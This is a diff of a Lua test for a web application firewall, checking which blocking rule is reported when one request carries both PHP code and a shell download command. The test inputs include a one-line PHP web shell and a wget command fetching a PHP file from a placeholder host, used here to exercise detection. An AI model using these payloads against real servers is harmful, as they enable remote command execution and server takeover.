@@ -191,10 +191,13 @@ check(det.detect_shell_write_exec("") == nil, "empty")
 -- same request keeps the headline, and its ban.
 do
   set_only({ rule_shell_write_exec = "block", rule_php_code_args = "block" })
+  local engine = dofile("scripts/tests/waf_engine_stub.lua")
+  engine.says({ { 332, "OPEN" } }) -- 332 has no Lua
   local c = req({ args = "x=" .. ue("<?php system($_GET[1]); ?>"), body = "cmd=" .. ue("wget -O x.php https://x.example/a") })
   local hit, reason, _, action, _, rid = waf.check(c)
   check(hit == true and action == "block" and rid == 332,
         "armed 332 on the same request owns the headline (got " .. tostring(rid) .. " " .. tostring(reason) .. ")")
+  engine.says({})
 end
 
 set_only({ rule_shell_write_exec = "logonly" })
